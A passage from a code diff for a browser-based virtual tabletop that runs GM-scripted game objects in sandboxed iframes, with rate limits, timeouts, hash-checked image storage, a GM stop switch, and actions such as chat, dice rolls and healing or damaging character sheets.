+  f.setAttribute('sandbox', 'allow-scripts'); f.setAttribute('referrerpolicy', 'no-referrer'); f.setAttribute('allow', '');
+  f.className = 'objframe'; f.title = opts.title || 'Object'; f.srcdoc = objSrcdoc();
+  const x = { f, code, calls: new Map(), seq: 0, ready: false, q: [], dead: false, n: 0, nT: 0, onAct: opts.onAct, onSize: opts.onSize, view: !!opts.view };
+  OFR.add(x);
+  if (!objMsgOn) { objMsgOn = true; addEventListener('message', objOnMsg); }
+  return x;
+}
+function objKill(x, why) {
+  if (x.dead) return; x.dead = true; OFR.delete(x);
+  for (const [, c] of x.calls) { clearTimeout(c.t); c.no(new Error(why || 'stopped')); }
+  x.calls.clear(); x.f.remove();
+}
+function objOnMsg(e) {
+  let x = null; for (const y of OFR) if (y.f.contentWindow && e.source === y.f.contentWindow) { x = y; break; }
+  if (!x) return;
+  // a frame that sends more than 100 messages a second is ended
+  const now = Date.now(); if (now - x.nT > 1000) { x.nT = now; x.n = 0; } if (++x.n > 100) { objKill(x, 'flood'); return; }
+  const m = e.data; if (!m || typeof m !== 'object' || typeof m.t !== 'string') return;
+  if (m.t === 'ready' && !x.ready) {
+    x.ready = true;
+    x.f.contentWindow.postMessage({ t: 'init', code: x.code, pre: OBJ_PRELUDE, view: x.view, ink: getComputedStyle(document.body).color, rm: reduceMotion.matches, hc: !!A11Y.contrast }, '*');
+    for (const q of x.q.splice(0)) x.f.contentWindow.postMessage(q, '*');
+  } else if (m.t === 'res' && typeof m.id === 'number') {
+    const c = x.calls.get(m.id); if (!c) return; x.calls.delete(m.id); clearTimeout(c.t);
+    if (m.ok === true) c.ok(m.v); else c.no(new Error(typeof m.err === 'string' ? m.err.slice(0, 200) : 'error'));
+  } else if (m.t === 'act' && typeof m.a === 'string' && x.onAct) x.onAct(m.a.slice(0, 24));
+  else if (m.t === 'size' && fin(m.h) && x.onSize) x.onSize(Math.max(40, Math.min(600, m.h)));
+}
+function objCall(x, op, a) {
+  if (x.dead) return Promise.reject(new Error('stopped'));
+  return new Promise((ok, no) => {
+    const id = ++x.seq, msg = { t: 'call', id, op, a };
+    // the frame answers or ends the worker well within this; no answer at all means the frame itself is stuck
+    const t = setTimeout(() => { x.calls.delete(id); no(new Error('time')); objKill(x, 'time'); }, OBJ_HOST_MS + (x.ready ? 0 : 3000));
+    x.calls.set(id, { ok, no, t });
+    if (x.ready) x.f.contentWindow.postMessage(msg, '*'); else x.q.push(msg);
+  });
+}
+function objBrainHost() {
+  let h = $('#objBrains'); if (!h) { h = el('div'); h.id = 'objBrains'; h.hidden = true; h.setAttribute('aria-hidden', 'true'); document.body.append(h); }
+  return h;
+}
+// the writer's hidden frames, one per object, made again when the code changes or the frame was ended
+const OBRAIN = new Map();
+function objBrain(id, code) {
+  let x = OBRAIN.get(id);
+  if (x && !x.dead && x.code === code) return x;
+  if (x) objKill(x);
+  x = objFrame(code, { title: 'Object (hidden)' }); objBrainHost().append(x.f); OBRAIN.set(id, x);
+  return x;
+}
+function objBrainsTidy() {
+  for (const [id, x] of [...OBRAIN]) if (!OBJS.has(id) || !objWriterHere()) { objKill(x); OBRAIN.delete(id); }
+}
+
+/* --- instance docs: paced writes (at most two a second per object), the lobby's copy, solo in this browser --- */
+function objWrite(id, d) {
+  const cur = OBJS.get(id);
+  if (d) { d = { ...d, ts: docTs(cur && cur.ts) }; OBJS.set(id, d); } else OBJS.delete(id);
+  objsChanged();
+  if (!shared()) { lsSet('tt.objs', Object.fromEntries(OBJS)); return null; }
+  let p = OPEND.get(id); if (!p) OPEND.set(id, p = { t: 0, busy: 0, last: 0, held: undefined, w: null });
+  if (!p.t) {
+    p.w = new Promise(res => {
+      p.t = setTimeout(() => {
+        p.t = 0; p.last = Date.now(); p.busy++;
+        const doc = OBJS.get(id), ts = doc ? doc.ts : 0, ref = db.doc(`${lobbyPath()}/objects/${id}`);
+        const w = doc ? ref.set(doc) : ref.delete(); w.catch(writeErr);
+        w.then(res, res);
+        w.finally(() => {
+          if (--p.busy || p.t) return;
+          OPEND.delete(id);
+          if (p.held && p.held.ts > ts) { OBJS.set(id, p.held); objsChanged(); }
+        });
+      }, Math.max(0, 500 - (Date.now() - p.last)));
+    });
+  }
+  return p.w;
+}
+function onObjsSnap(docs) {
+  const seen = new Set();
+  for (const [id, raw] of docs) {
+    if (!objId(id)) continue; const d = cleanObj(raw); if (!d) continue; seen.add(id);
+    const p = OPEND.get(id); if (p) { p.held = d; continue; }
+    OBJS.set(id, d);
+  }
+  for (const id of [...OBJS.keys()]) if (!seen.has(id) && !OPEND.has(id)) OBJS.delete(id);
+  objsReady = true; objsChanged();
+}
+function subscribeObjects() {
+  OBJS = new Map(); OPEND.clear(); OSEC.clear(); OBUD.clear(); OBJLOG.length = 0; OBJSTOP = false; objsReady = false; OMAPZ.clear();
+  for (const [, x] of OBRAIN) objKill(x); OBRAIN.clear();
+  if (!shared()) {
+    const st = lsGet('tt.objs', {}) || {};
+    for (const [id, raw] of Object.entries(st)) { const d = objId(id) && cleanObj(raw); if (d) OBJS.set(id, d); }
+    OBJSTOP = lsGet('tt.objstop', false) === true; objsReady = true; objsChanged(); return;
+  }
+  lobbySubs.push(db.collection(`${lobbyPath()}/objects`).onSnapshot(s => onObjsSnap(s.docs.map(d => [d.id, d.data()])), () => {}));
+  lobbySubs.push(db.doc(`${lobbyPath()}/state/objects`).onSnapshot(s => { OBJSTOP = !!(s.exists && (s.data() || {}).stop === true); objsChanged(); }, () => {}));
+}
+function objStopAll(on) {
+  OBJSTOP = !!on; objsChanged();
+  if (!shared()) { lsSet('tt.objstop', OBJSTOP); return; }
+  db.doc(`${lobbyPath()}/state/objects`).set({ stop: OBJSTOP }).catch(writeErr);
+}
+let objsT = 0;
+function objsChanged() {
+  clearTimeout(objsT);
+  objsT = setTimeout(() => { renderObjTray(); requestDraw(); objViewsRefresh(); objSheetBoxesRefresh(); if ($('#objGmWin')) renderObjGm(); objMapSoon(); objBrainsTidy(); }, 30);
+}
+// secret state: the lobby owner's private scope, never in the lobby (a co-owner writing can't read it: their objects get none)
+const objSecPath = id => `data/users/${S.owner}/objsecret/${S.lobby}/${id}`;
+const objSecOk = () => !shared() || (!!S.uid && S.uid === S.owner);
+async function objSecretGet(id) {
+  if (OSEC.has(id)) return OSEC.get(id);
+  let v = null;
+  if (!shared()) v = ((lsGet('tt.objsecret', {}) || {})[id]) ?? null;
+  else if (objSecOk()) { try { const s = await db.doc(objSecPath(id)).get(); v = s.exists ? objJson((s.data() || {}).s) : null; } catch { v = null; } }
+  OSEC.set(id, v); return v;
+}
+function objSecretPut(id, v) {
+  OSEC.set(id, v);
+  if (!shared()) { const all = lsGet('tt.objsecret', {}) || {}; if (v == null) delete all[id]; else all[id] = v; lsSet('tt.objsecret', all); return; }
+  if (!objSecOk()) return;
+  const ref = db.doc(objSecPath(id)); (v == null ? ref.delete() : ref.set({ s: v })).catch(writeErr);
+}
+
+/* --- pictures: content-hashed, chunked like map backgrounds, cached in this browser by hash --- */
+const OASRC = new Map(), OAIMG = new Map(), OAHIT = new Map();
+async function objHashOf(src) {
+  const b = await crypto.subtle.digest('SHA-256', new TextEncoder().encode(src));
+  return Array.from(new Uint8Array(b).slice(0, 16), x => x.toString(16).padStart(2, '0')).join('');
+}
+// a picture made small enough: WebP (keeps see-through parts), stepping down size and quality until it fits;
+// an SVG is drawn into pixels, a GIF keeps its first frame. → { src, shrunk } or null
+async function objShrink(src) {
+  if (typeof src !== 'string' || !/^data:image\/(png|jpeg|webp|gif|svg\+xml)[;,]/.test(src)) return null;
+  if (/^data:image\/(png|jpeg|webp);base64,/.test(src) && src.length <= OBJ_IMG_MAX) return { src, shrunk: false };
+  const im = await loadImg(src); if (!im || !im.naturalWidth) return null;
+  let side = Math.min(1024, Math.max(im.naturalWidth, im.naturalHeight)), q = 0.9;
+  for (let i = 0; i < 12; i++) {
+    const k = side / Math.max(im.naturalWidth, im.naturalHeight), c = document.createElement('canvas');
+    c.width = Math.max(1, Math.round(im.naturalWidth * k)); c.height = Math.max(1, Math.round(im.naturalHeight * k));
+    c.getContext('2d').drawImage(im, 0, 0, c.width, c.height);
+    let out = c.toDataURL('image/webp', q); if (!out.startsWith('data:image/webp')) out = c.toDataURL('image/png');
+    if (out.length <= OBJ_IMG_MAX) return { src: out, shrunk: true };
+    if (q > 0.6) q -= 0.15; else side = Math.round(side * 0.75);
+  }
+  return null;
+}
+// → its hash, or null; the GM is told when the picture was made smaller
+async function objAssetPut(raw) {
+  const r = await objShrink(raw); if (!r) { toast('That picture could not be used for an object.'); return null; }
+  if (r.shrunk) toast(`The picture was made smaller to fit (${(r.src.length / 1e6).toFixed(2)} MB).`);
+  const h = await objHashOf(r.src);
+  await objAssetStore(h, r.src);
+  return h;
+}
+async function objAssetStore(h, src) {
+  if (!objHash(h) || !/^data:image\/(png|jpeg|webp);base64,/.test(src) || src.length > OBJ_IMG_MAX) return false;
+  OASRC.set(h, src); dkIdbPut('obj/' + h, src).catch(() => {});
+  if (!shared()) return true;
+  try { const head = await db.doc(`${lobbyPath()}/assets/${h}`).get(); if (head.exists) return true; } catch {}
+  const chunks = []; for (let i = 0; i < src.length; i += BG_CHUNK) chunks.push(src.slice(i, i + BG_CHUNK));
+  try {
+    for (let i = 0; i < chunks.length; i++) await db.doc(`${lobbyPath()}/assetdata/${h}_${i}`).set({ d: chunks[i] });
+    await db.doc(`${lobbyPath()}/assets/${h}`).set({ n: chunks.length, b: src.length, mime: src.slice(5, src.indexOf(';')) });
+  } catch (e) { writeErr(e); return false; }
+  return true;
+}
+async function objAssetSrc(h) {
+  if (!objHash(h)) return '';
+  if (OASRC.has(h)) return OASRC.get(h);
+  let src = ''; try { src = String((await dkIdbGet('obj/' + h)) || ''); } catch {}
+  if (!src && shared()) {
+    try {
+      const head = await db.doc(`${lobbyPath()}/assets/${h}`).get(), n = head.exists ? Math.min(8, +(head.data() || {}).n || 0) : 0;
+      const parts = await Promise.all(Array.from({ length: n }, (_, i) => db.doc(`${lobbyPath()}/assetdata/${h}_${i}`).get().then(c => (c.exists ? String((c.data() || {}).d || '') : ''))));
+      src = parts.join('');
+      // the hash is checked: a changed chunk can't swap in another picture
+      if (src && (await objHashOf(src)) !== h) src = '';
+      if (src) dkIdbPut('obj/' + h, src).catch(() => {});
+    } catch { src = ''; }
+  }
+  if (!/^data:image\/(png|jpeg|webp);base64,/.test(src)) src = '';
+  OASRC.set(h, src); return src;
+}
+// the loaded picture for a hash, or null while it loads (the board is drawn again once it's here)
+function objImg(h) {
+  if (!objHash(h)) return null;
+  const c = OAIMG.get(h); if (c) return c.img;
+  const ent = { img: null }; OAIMG.set(h, ent);
+  objAssetSrc(h).then(src => src && loadImg(src)).then(im => { if (im) { ent.img = im; requestDraw(); objsChanged(); } });
+  return null;
+}
+const objPicHash = o => o && (o.imgs[o.img] || Object.values(o.imgs)[0]) || '';
+// see-through parts of the picture don't count as the piece: its alpha, read from a small copy
+function objAlphaAt(h, im, u, v) {
+  let a = OAHIT.get(h);
+  if (!a) { const c = document.createElement('canvas'), k = 64 / Math.max(im.width, im.height); c.width = Math.max(1, Math.round(im.width * k)); c.height = Math.max(1, Math.round(im.height * k)); const x = c.getContext('2d', { willReadFrequently: true }); x.drawImage(im, 0, 0, c.width, c.height); a = { w: c.width, h: c.height, d: x.getImageData(0, 0, c.width, c.height).data }; OAHIT.set(h, a); }
+  const px = Math.floor(u * a.w), py = Math.floor(v * a.h); if (px < 0 || py < 0 || px >= a.w || py >= a.h) return 0;
+  return a.d[(py * a.w + px) * 4 + 3];
+}
+
+/* --- the piece on the board --- */
+const objSz = s => fin(s.sz) ? s.sz : SQ;
+function drawBoardObject(s) {
+  const o = OBJS.get(s.oid), sz = objSz(s), h = objPicHash(o), im = h && objImg(h);
+  ctx.save(); ctx.translate(s.x, s.y); if (s.rot) ctx.rotate(s.rot * Math.PI / 180);
+  ctx.shadowColor = 'rgba(0,0,0,.4)'; ctx.shadowBlur = 8; ctx.shadowOffsetY = 3;
+  if (im) { const k = sz / Math.max(im.width, im.height); ctx.drawImage(im, -im.width * k / 2, -im.height * k / 2, im.width * k, im.height * k); }
+  else {
+    ctx.beginPath(); ctx.roundRect(-sz * 0.4, -sz * 0.4, sz * 0.8, sz * 0.8, sz * 0.18); ctx.fillStyle = T.panel || '#2b2f36'; ctx.fill(); ctx.shadowColor = 'transparent';
+    ctx.lineWidth = 2; ctx.strokeStyle = T.ink; ctx.stroke();
+    ctx.fillStyle = T.ink; ctx.font = `700 ${Math.round(sz * 0.36)}px ${FONT.b}`; ctx.textAlign = 'center'; ctx.textBaseline = 'middle';
+    ctx.fillText(((o && o.label) || '?').trim().charAt(0).toUpperCase(), 0, 1);
+  }
+  ctx.restore();
+  if (o && (o.stop || OBJSTOP)) { ctx.save(); ctx.globalAlpha *= 0.85; ctx.fillStyle = '#b3261e'; ctx.beginPath(); ctx.arc(s.x + sz * 0.4, s.y - sz * 0.4, 6, 0, Math.PI * 2); ctx.fill(); ctx.restore(); }
+}
+function objHit(s, p, extra) {
+  const sz = objSz(s), dx = p.x - s.x, dy = p.y - s.y;
+  if (Math.abs(dx) > sz / 2 + extra || Math.abs(dy) > sz / 2 + extra) return false;
+  const o = OBJS.get(s.oid), h = objPicHash(o), c = h && OAIMG.get(h), im = c && c.img;
+  if (!im || extra > 6) return true;
+  const k = sz / Math.max(im.width, im.height), w = im.width * k, hh = im.height * k;
+  // thin pictures (a lever's handle) are hard to hit exactly: any opaque pixel within a few screen pixels counts
+  const r = Math.max(extra, 1) * 1.5, at = (ox, oy) => objAlphaAt(h, im, (dx + ox + w / 2) / w, (dy + oy + hh / 2) / hh) > 24;
+  return at(0, 0) || [[r, 0], [-r, 0], [0, r], [0, -r], [r, r], [-r, r], [r, -r], [-r, -r]].some(([ox, oy]) => at(ox, oy));
+}
+function objBoardMenu(id, cx, cy) {
+  const s = S.shapes.get(id), o = s && OBJS.get(s.oid); if (!o) return;
+  openCtx(cx, cy, [...objActItems(s.oid, o), 'sep',
+    { label: 'Look closer', icon: 'eye-target', fn: () => objOpen(s.oid) },
+    !isSpectator() && { label: o.lock && !amGM() ? 'Locked by the GM' : 'Pick it up', icon: 'grab', disabled: o.lock && !amGM(), fn: () => objAsk({ op: 'pick', id: s.oid }) },
+    amGM() && { label: o.lock ? 'Let players pick it up' : 'Lock it (players can\'t pick it up)', icon: 'padlock', fn: () => objAsk({ op: 'lock', id: s.oid, on: !o.lock }) },
+  ], o.label);
+}
+
+/* --- asking the writer --- */
+async function objAsk(data) {
+  if (objNoWriter()) { toast('Objects wait for the GM: nothing happens until the GM is at the table.'); return null; }
+  const r = await askGM('obj', data);
+  if (r && !r.ok && !r.dup && r.msg) toast(r.msg);
+  return r;
+}
+function objActItems(id, o) {
+  const can = objMayUse(o, meId(), amGM()) && !isSpectator(), wait = objNoWriter(), off = o.stop || OBJSTOP;
+  return o.acts.map(a => ({ label: a, icon: 'magic-swirl', disabled: !can || wait || off, hint: off ? 'Stopped by the GM' : wait ? 'Waiting for the GM' : !can ? 'Only its holder can' : '', fn: () => objAsk({ op: 'act', id, a }) }));
+}
+// who may use an object: its holder, the GM, anyone at the table when it lies on the map, the sheet's player when it's gear
+function objMayUse(o, who, host) {
+  if (host) return true;
+  if (o.place.k === 'map') return true;
+  if (o.place.k === 'sheet') { const e = ENTS.get(o.place.ent); return o.holder === who || (!!e && e.owner === who); }
+  return o.holder === who;
+}
+
+/* --- the writer: requests from everyone, events from the table --- */
+// the sheet an object works on: the one it is attached to, else its holder's character in this game
+function objHolderEnt(o) {
+  if (o.place.k === 'sheet') return ENTS.get(o.place.ent) || null;
+  return [...ENTS.values()].find(e => e.kind === 'char' && e.owner === o.holder && (!e.sys || e.sys === S.rules.sys) && e.linked !== false) || null;
+}
+function objSheetInfo(e) {
+  if (!e) return null;
+  const d = e.data || {}, hp = hpOf(e);
+  return {
+    name: clampStr(d.name || e.name || '', 40), hp: hp ? hp.cur : null, hpMax: hp ? hp.max : null,
+    tempHp: fin(+d.hptemp) && d.hptemp !== '' ? +d.hptemp : null, conditions: condsOf(e).map(c => c[0]).slice(0, 30),
+    items: (Array.isArray(d.inv) ? d.inv : []).map(i => clampStr((i && i.name) || '', 40)).slice(0, 60),
+    level: fin(+d.level) && d.level !== '' ? +d.level : null,
+  };
+}
+function objWho(who) { return clampStr(whoName(who, who === meId() ? ((S.me || {}).name || 'Someone') : 'Someone'), 30); }
+const OQ = new Map();
+function objRun(id, ev, by) {
+  const p = (OQ.get(id) || Promise.resolve()).then(() => objRun1(id, ev, by)).catch(e => { console.warn(e); return { ok: false, msg: 'The object stumbled.' }; });
+  OQ.set(id, p); p.finally(() => { if (OQ.get(id) === p) OQ.delete(id); });
+  return p;
+}
+async function objRun1(id, ev, by) {
+  const o = OBJS.get(id); if (!o) return { ok: false, msg: 'That object is gone.' };
+  if (OBJSTOP) return { ok: false, msg: 'The GM has stopped all objects.' };
+  if (o.stop) return { ok: false, msg: `${o.label} is stopped.` };
+  const b = OBUD.get(id) || { t: [], miss: [] }; OBUD.set(id, b);
+  const now = Date.now(); b.t = b.t.filter(t => now - t < 60000);
+  if (b.t.length >= OBJ_EV_MIN) { if (ev.type === 'action') return { ok: false, msg: `${o.label} is busy: too much at once. Try again in a minute.` }; return { ok: false, msg: '' }; }
+  b.t.push(now);
+  const secret = await objSecretGet(id), hold = objHolderEnt(o);
+  const full = { ...ev, by: by ? { who: by, name: objWho(by) } : null, holder: objSheetInfo(hold) };
+  let r;
+  try { r = await objCall(objBrain(id, o.code), 'ev', { ev: full, state: o.state, secret }); }
+  catch (e) {
+    const why = String(e && e.message || e);
+    if (why === 'time' || why === 'flood') {
+      b.miss = b.miss.filter(t => now - t < 600000).concat(now);
+      if (b.miss.length >= 3) { objWrite(id, { ...OBJS.get(id), stop: true }); objLogAdd({ oid: id, label: o.label, who: by, what: ev.type, said: [`stopped: it ran too long or sent too much three times in ten minutes (${why})`] }); }
+    }
+    objLogAdd({ oid: id, label: o.label, who: by, what: ev.name || ev.type, said: [`error: ${why}`] });
+    return { ok: false, msg: ev.type === 'action' ? `${o.label} didn't work (${clampStr(why, 80)}).` : '' };
+  }
+  if (!r || typeof r !== 'object') return { ok: false, msg: '' };
+  const cur = OBJS.get(id); if (!cur) return { ok: false, msg: 'That object is gone.' };
+  if (jsonSize(r.state) > OBJ_STATE_MAX || jsonSize(r.secret) > OBJ_STATE_MAX) { objLogAdd({ oid: id, label: o.label, who: by, what: ev.type, said: ['error: its state grew too large'] }); return { ok: false, msg: `${o.label}'s state grew too large.` }; }
+  const before = cur, next = objMetaInto(cur, r);
+  next.state = objJson(r.state); next.v = (cur.v || 0) + 1;
+  const writes = [objWrite(id, next)];
+  const secChanged = JSON.stringify(r.secret ?? null) !== JSON.stringify(secret ?? null);
+  if (secChanged) objSecretPut(id, objJson(r.secret));
+  const done = objDo(next, Array.isArray(r.actions) ? r.actions.slice(0, 10) : [], hold);
+  const changed = JSON.stringify(before.state) !== JSON.stringify(next.state);
+  if (done.said.length || changed || secChanged || ev.type === 'action') objLogAdd({
+    oid: id, label: next.label, who: by, what: ev.type === 'action' ? ev.name : ev.type, said: done.said.length ? done.said : [changed ? 'changed its state' : 'did nothing'],
+    undo: () => { const now2 = OBJS.get(id); if (now2) objWrite(id, { ...now2, state: before.state, label: before.label, desc: before.desc, acts: before.acts, img: before.img, v: (now2.v || 0) + 1 }); if (secChanged) objSecretPut(id, secret); done.undo.forEach(f => { try { f(); } catch (e) { console.warn(e); } }); },
+  });
+  return { ok: true, msg: done.said.length ? `${next.label}: ${clampStr(done.said.join(', '), 120)}` : '', w: writes.filter(Boolean) };
+}
+// label, description, buttons, listens, picture: what the code says about itself, checked like a doc from the lobby
+function objMetaInto(o, r) {
+  const c = cleanObj({ ...o, label: r.label, desc: r.desc, acts: r.acts, ears: r.ears, img: r.image, imgs: o.imgs });
+  return { ...o, label: c.label, desc: c.desc, acts: c.acts, ears: c.ears, img: o.imgs[c.img] ? c.img : o.img };
+}
+const OBJ_ROLLS = new Map();            // labels of rolls objects made lately, so they don't hear themselves
+// what the code asked for, done here; → { said: [...], undo: [...] }
+function objDo(o, acts, hold) {
+  const said = [], undo = [], name = o.label;
+  for (const a of acts) {
+    if (!a || typeof a !== 'object' || !OBJ_DOS.includes(a.do)) continue;
+    if (a.do === 'chat' && typeof a.text === 'string' && a.text.trim()) {
+      const lid = newId(); addLog({ k: 'msg', text: clampStr(a.text, 500), from: { t: 'obj', n: clampStr(name, 40) } }, lid);
+      said.push('posted to chat');
+      undo.push(() => { if (shared()) db.doc(lobbyPath() + '/log/' + lid).delete().catch(writeErr); else { S.log = S.log.filter(m => m.id !== lid); renderLog(); } });
+    } else if (a.do === 'whisper' && typeof a.text === 'string' && a.text.trim()) {
+      const text = `${clampStr(name, 40)}: ${clampStr(a.text, 480)}`;
+      if (shared() && o.holder && o.holder !== meId()) {
+        const wid = newId();
+        db.doc(`${lobbyPath()}/whispers/${wid}`).set({ k: 'msg', text, members: [meId(), o.holder], from: meId(), uid: S.uid || 'local', n: clampStr(name, 40), a: '', c: (S.me || {}).color || '#7a8597', ts: Date.now() }).catch(writeErr);
+        said.push(`whispered to ${objWho(o.holder)}`);
+        undo.push(() => db.doc(`${lobbyPath()}/whispers/${wid}`).delete().catch(writeErr));
+      } else { toast(text); said.push('whispered to you'); }
+    } else if (a.do === 'roll' && typeof a.expr === 'string') {
+      const lbl = clampStr(`${name}${typeof a.label === 'string' && a.label ? ': ' + a.label : ''}`, 80);
+      OBJ_ROLLS.set(lbl, Date.now());
+      const e = doRoll(clampStr(a.expr, 60), lbl, { table: true, open: true });
+      if (e) said.push(`rolled ${clampStr(a.expr, 30)}`);
+    } else if ((a.do === 'heal' || a.do === 'damage' || a.do === 'cond') && hold) {
+      const e = hold, beforeD = JSON.parse(JSON.stringify(e.data || {}));
+      if (a.do === 'cond') {
+        const k = typeof a.name === 'string' ? a.name.slice(0, 40) : '';
+        if (!condDef(e.sys, k)) continue;
+        sheetCond(e, k, a.on === false ? 0 : Math.max(1, Math.min(10, Math.round(+a.v || 1))));
+        said.push(`${a.on === false ? 'took' : 'gave'} ${k} ${a.on === false ? 'from' : 'to'} ${clampStr(e.data.name || e.name, 24)}`);
+      } else {
+        const n = Math.max(0, Math.min(999, Math.round(+a.n || 0))); if (!n) continue;
+        const note = sysApply(e, n, a.do === 'heal' ? 'heal' : 'damage'); if (note === null) continue;
+        said.push(`${a.do === 'heal' ? 'healed' : 'hurt'} ${clampStr(e.data.name || e.name, 24)} (${note})`);
+      }
+      persistEnt(e); refreshEntWin(e.id, true); requestDraw();
+      const afterD = JSON.parse(JSON.stringify(e.data || {}));
+      // only the fields this touched go back, so edits made since stay
+      undo.push(() => {
+        for (const k of new Set([...Object.keys(beforeD), ...Object.keys(afterD)])) {
+          if (JSON.stringify(beforeD[k]) === JSON.stringify(afterD[k]) || JSON.stringify(e.data[k]) !== JSON.stringify(afterD[k])) continue;
+          if (beforeD[k] === undefined) delete e.data[k]; else e.data[k] = JSON.parse(JSON.stringify(beforeD[k]));
+        }
+        persistEnt(e); refreshEntWin(e.id, true); requestDraw();
+      });
+    }
+  }
+  return { said, undo };
+}
+function objLogAdd(x) {
+  OBJLOG.push({ ...x, ts: Date.now(), done: false }); while (OBJLOG.length > 100) OBJLOG.shift();
+  if ($('#objGmWin')) renderObjGm();
+}
+// requests: everyone's clicks and moves come here, on the writer, one at a time
+gmHandles('obj', async (d, from) => {
+  const host = !!from.host, who = typeof from.who === 'string' ? from.who : '';
+  if (!host && roleOf(from.uid) === 'spectator') return { ok: false, msg: 'Watchers can\'t use objects.' };
+  if (d.op === 'make') {
+    if (!host) return { ok: false, msg: 'Only the GM makes objects.' };
+    if (typeof d.code !== 'string' || !d.code.trim() || d.code.length > OBJ_CODE_MAX) return { ok: false, msg: 'That code is empty or too long.' };
+    const imgs = {}; if (d.imgs && typeof d.imgs === 'object') for (const [k, h] of Object.entries(d.imgs).slice(0, 16)) if (typeof k === 'string' && k.length <= 24 && objHash(h)) imgs[k] = h;
+    const id = newId(), x = objFrame(d.code, { title: 'Object (hidden)' });
+    objBrainHost().append(x.f);
+    let m; try { m = await objCall(x, 'meta', {}); } catch (e) { objKill(x); return { ok: false, msg: `The code didn't start: ${clampStr(String(e && e.message || e), 120)}` }; }
+    objKill(x);
+    if (jsonSize(m.state) > OBJ_STATE_MAX) return { ok: false, msg: 'Its state is too large.' };
+    const base = { code: d.code, state: objJson(m.state), holder: typeof d.to === 'string' && d.to ? d.to.slice(0, 60) : who, place: { k: 'tray' }, templateId: typeof d.templateId === 'string' ? d.templateId.slice(0, 40) : '', imgs, img: '', label: 'An object', desc: '', acts: [], ears: [], lock: false, stop: false, v: 1, ts: 0 };
+    const o = objMetaInto(base, m); if (!o.img) o.img = Object.keys(imgs)[0] || '';
+    const w = objWrite(id, o);
+    objRun(id, { type: 'init' }, who);
+    return { ok: true, msg: `Made ${o.label}.`, id, w: [w].filter(Boolean) };
+  }
+  if (!objId(d.id)) return { ok: false, msg: '' };
+  const o = OBJS.get(d.id); if (!o) return { ok: false, msg: 'That object is gone.' };
+  const mine = host || o.holder === who;
+  if (d.op === 'act') {
+    if (typeof d.a !== 'string' || !o.acts.includes(d.a)) return { ok: false, msg: `${o.label} can't do that now.` };
+    if (!objMayUse(o, who, host)) return { ok: false, msg: `Only whoever holds ${o.label} can use it.` };
+    return objRun(d.id, { type: 'action', name: d.a }, who);
+  }
+  if (d.op === 'put') {
+    if (!mine) return { ok: false, msg: `${o.label} isn't yours to put down.` };
+    if (!fin(d.x) || !fin(d.y) || Math.abs(d.x) > 1e6 || Math.abs(d.y) > 1e6) return { ok: false, msg: '' };
+    const sc = typeof d.sc === 'string' && (d.sc === 'main' || S.scenes.some(x => x.id === d.sc)) ? d.sc : 'main';
+    if (o.place.k === 'map') { const s0 = S.shapes.get(o.place.sid); if (s0) removeShape(o.place.sid); }
+    const sid = newId(), shape = { t: 'object', x: Math.round(d.x), y: Math.round(d.y), oid: d.id, sz: SQ, w: 0, sc, gm: false, uid: who, ts: Date.now() };
+    const ws = putShape(sid, shape);
+    objWrite(d.id, { ...o, place: { k: 'map', sid } });
+    objRun(d.id, { type: 'placed' }, who);
+    return { ok: true, msg: `${o.label} is on the map.`, w: [ws].filter(Boolean) };
+  }
+  if (d.op === 'pick') {
+    if (o.place.k !== 'map') return { ok: false, msg: `${o.label} isn't on the map.` };
+    if (o.lock && !host) return { ok: false, msg: `The GM has locked ${o.label} in place.` };
+    if (S.shapes.has(o.place.sid)) removeShape(o.place.sid);
+    objWrite(d.id, { ...o, holder: who, place: { k: 'tray' } });
+    objRun(d.id, { type: 'picked' }, who);
+    return { ok: true, msg: `You have ${o.label}.` };
+  }
+  if (d.op === 'give') {
+    if (!mine) return { ok: false, msg: `${o.label} isn't yours to hand over.` };
+    if (typeof d.to !== 'string' || !tablePeople().some(p => p.id === d.to)) return { ok: false, msg: 'That person isn\'t at this table.' };
+    if (o.place.k === 'map' && S.shapes.has(o.place.sid)) removeShape(o.place.sid);
+    objWrite(d.id, { ...o, holder: d.to, place: { k: 'tray' } });
+    return { ok: true, msg: `${o.label} went to ${objWho(d.to)}.` };
+  }
+  if (d.op === 'attach') {
+    const e = typeof d.ent === 'string' && ENTS.get(d.ent);
+    if (!mine || !e || (!host && e.owner !== who)) return { ok: false, msg: 'Objects go onto your own sheets.' };
+    if (o.place.k === 'map' && S.shapes.has(o.place.sid)) removeShape(o.place.sid);
+    objWrite(d.id, { ...o, place: { k: 'sheet', ent: e.id } });
+    return { ok: true, msg: `${o.label} is on ${clampStr(e.data.name || e.name, 30)}'s sheet.` };
+  }
+  if (d.op === 'detach') {
+    if (!mine && !(o.place.k === 'sheet' && (ENTS.get(o.place.ent) || {}).owner === who)) return { ok: false, msg: '' };
+    objWrite(d.id, { ...o, holder: host ? o.holder : who, place: { k: 'tray' } });
+    return { ok: true, msg: '' };
+  }
+  if (!host) return { ok: false, msg: 'Only the GM can do that.' };
+  if (d.op === 'lock') { objWrite(d.id, { ...o, lock: !!d.on }); return { ok: true, msg: '' }; }
+  if (d.op === 'stop') { OBUD.delete(d.id); objWrite(d.id, { ...o, stop: !!d.on }); return { ok: true, msg: '' }; }
+  if (d.op === 'del') {
+    if (o.place.k === 'map' && S.shapes.has(o.place.sid)) removeShape(o.place.sid);
+    objWrite(d.id, null); objSecretPut(d.id, null);
+    return { ok: true, msg: `${o.label} is gone.` };
+  }
+  return { ok: false, msg: '' };
+});
+// events from the table reach the objects that listen for them (writer only; nothing while stopped)
+function objFeed(type, ev) {
+  if (!objsReady || OBJSTOP || !objWriterHere()) return;
+  for (const [id, o] of OBJS) if (!o.stop && o.ears.includes(type)) objRun(id, { type, ...ev }, ev.who || null);
+}
+function objOnLog(m) {
+  if (!m || (m.from && typeof m.from === 'object' && m.from.t === 'obj') || m.hidden) return;
+  const who = (m.uid && (whoOf(m.uid) || 'u_' + m.uid)) || null;
+  if (m.k === 'msg' && typeof m.text === 'string') objFeed('chat', { text: m.text.slice(0, 500), name: clampStr(m.n || '', 30), who });
+  else if (m.k === 'roll' && fin(+m.total)) {
+    const t = OBJ_ROLLS.get(m.label); if (t && Date.now() - t < 15000) return;
+    objFeed('roll', { total: +m.total, expr: clampStr(m.expr || '', 60), label: clampStr(m.label || '', 80), name: clampStr(m.an || m.n || '', 30), who });
+  }
+}
+// tokens coming near, in and out of a piece: the writer works it out from the board
+const OMAPZ = new Map();
+let omapT = 0, ohealT = 0;
+function objMapSoon() { clearTimeout(omapT); omapT = setTimeout(objMapTick, 150); }
+function objMapTick() {
+  if (!objsReady || !objWriterHere()) { OMAPZ.clear(); return; }
